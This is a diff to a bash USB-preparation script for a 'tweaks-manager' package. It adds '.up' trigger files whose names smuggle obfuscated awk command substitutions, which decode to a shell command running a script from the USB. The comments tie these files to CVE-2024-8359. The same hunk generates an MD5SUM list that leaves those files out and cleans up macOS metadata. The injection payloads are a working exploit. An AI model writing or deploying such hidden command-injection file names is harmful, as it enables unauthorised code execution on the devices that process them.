@@ -276,11 +276,33 @@ prepare_usb() {
   done
   ok "  $tweak_count tweaks copied"
 
-  # Strip macOS junk
-  find "$USB/tweaks-manager" \
-    \( -name '._*' -o -name '.DS_Store' \) \
+  # ── .up injection payloads (CVE-2024-8359) ──
+  info "creating .up trigger files..."
+  local UP_MNT='$(awk -v f=%c '"'"'BEGIN{s=f f f f f f f f f f f f f f f f f f f;system(sprintf(s,115,104,32,47,109,110,116,47,115,100,91,97,98,99,100,93,49,47,116))}'"'"').up'
+  local UP_TMP='$(awk -v f=%c '"'"'BEGIN{s=f f f f f f f f f f f f f f f f f f f f f f f;system(sprintf(s,115,104,32,47,116,109,112,47,109,110,116,47,115,100,91,97,98,99,100,93,49,47,116))}'"'"').up'
+  : > "$USB/${UP_MNT}" || warn "could not create .up payload (mnt)"
+  : > "$USB/${UP_TMP}" || warn "could not create .up payload (tmp/mnt)"
+  local up_count
+  up_count=$(find "$USB" -maxdepth 1 -name '*.up' 2>/dev/null | wc -l | tr -d ' ')
+  ok "  $up_count .up trigger files created"
+
+  # Strip macOS junk (before MD5SUM)
+  find "$USB" \( -name '._*' -o -name '.DS_Store' -o -name '.Trashes' \
+       -o -name '.Spotlight-V100' -o -name '.fseventsd' \) \
     -exec rm -rf {} + 2>/dev/null || true
-  rm -f "$USB/._t" "$USB/._tweaks.sh" 2>/dev/null
+
+  # ── MD5SUM ──
+  info "generating MD5SUM..."
+  ( export COPYFILE_DISABLE=1; cd "$USB" && find . -type f \
+      ! -name '*.up' ! -name 'MD5SUM' ! -name '.DS_Store' ! -name '._*' \
+      ! -path './.Spotlight-V100/*' ! -path './.fseventsd/*' ! -path './.Trashes/*' \
+      -exec md5 -r {} + | sed 's/ \.\// /' | sed 's/ /  /' > MD5SUM )
+  local md5_count
+  md5_count=$(wc -l < "$USB/MD5SUM" 2>/dev/null | tr -d ' ')
+  ok "  MD5SUM generated ($md5_count files)"
+
+  # Final macOS junk cleanup (writing MD5SUM can trigger new AppleDouble files)
+  find "$USB" \( -name '._*' -o -name '.DS_Store' \) -exec rm -f {} + 2>/dev/null || true
 
   sync
 
